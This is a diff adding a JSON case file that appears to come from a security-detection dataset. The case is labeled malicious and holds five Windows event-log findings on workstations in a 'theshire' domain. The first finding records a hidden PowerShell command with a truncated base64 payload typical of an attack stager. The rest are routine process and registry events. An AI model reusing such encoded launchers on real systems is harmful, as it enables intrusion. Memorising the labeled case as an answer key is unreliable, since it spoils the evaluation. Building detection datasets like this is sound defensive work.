@@ -1,0 +1,27 @@
+{
+  "case_id": "case-0221",
+  "ground_truth": "malicious",
+  "entity_of_interest": "WORKSTATION-221",
+  "findings": [
+    {
+      "id": "f0221_0",
+      "content": "EventID=800 Technique=T1021.002 Pipeline execution details for command line:         $tmpPtr = New-Object IntPtr .  Context Information:  DetailSequence=1 DetailTotal=1 SequenceNumber=1635 UserId=THESHIRE\\pgustavo HostName=Default Host HostVersion=5.1.18362.752 HostId=31ad459d-aec0-455f-bfd8-4ad41aacd9c0 HostApplication=C:\\windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -noP -sta -w 1 -enc SQBmACgAJABQAFMAVgBlAHIAcwBJAG8AbgBUAGEAQgBsAEUALgBQAFMAVgBFAHIAcwBJAG8AbgAuAE0AYQBKAE8AUgAgAC0ARwBlACAAMwApAHsAJAA0ADMAZABFADIAPQBbAHIAZQBmAF0ALgBBAFMAUwBlAG0AYgBMAFkALgBHAEUAVABUAHkAcABFACgAJwBTAHkAcwB0AGUAbQAuAE0AYQBuAGEAZwBlAG0A\u2026"
+    },
+    {
+      "id": "f0221_1",
+      "content": "EventID=10 Technique=T1021.002 TargetImage=C:\\windows\\System32\\svchost.exe SourceImage=C:\\windows\\system32\\svchost.exe GrantedAccess=0x1000 Hostname=WORKSTATION6.theshire.local"
+    },
+    {
+      "id": "f0221_2",
+      "content": "EventID=10 Technique=T1021.002 TargetImage=C:\\windows\\System32\\svchost.exe SourceImage=C:\\windows\\system32\\svchost.exe GrantedAccess=0x1000 Hostname=WORKSTATION5.theshire.local"
+    },
+    {
+      "id": "f0221_3",
+      "content": "EventID=12 Technique=T1021.002 Image=C:\\Program Files\\Common Files\\Microsoft Shared\\ClickToRun\\OfficeClickToRun.exe Hostname=WORKSTATION6.theshire.local"
+    },
+    {
+      "id": "f0221_4",
+      "content": "EventID=12 Technique=T1021.002 Image=C:\\windows\\System32\\svchost.exe Hostname=WORKSTATION5.theshire.local"
+    }
+  ]
+}
